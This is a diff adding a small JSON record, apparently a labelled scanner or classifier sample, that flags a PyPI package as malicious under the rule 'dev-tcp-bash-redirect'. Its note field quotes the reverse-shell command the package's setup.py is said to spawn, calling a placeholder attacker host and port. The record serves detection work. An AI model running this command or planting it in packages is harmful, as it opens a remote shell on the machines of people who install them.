@@ -1,0 +1,6 @@
+{
+  "verdict": "MALICIOUS",
+  "rule_hint": "dev-tcp-bash-redirect",
+  "incident_id": "PYPI-PKG-REVERSE-SHELL",
+  "note": "PyPI package whose setup.py spawns `bash -i >& /dev/tcp/<attacker>/<port> 0>&1`. The canonical /dev/tcp reverse shell."
+}
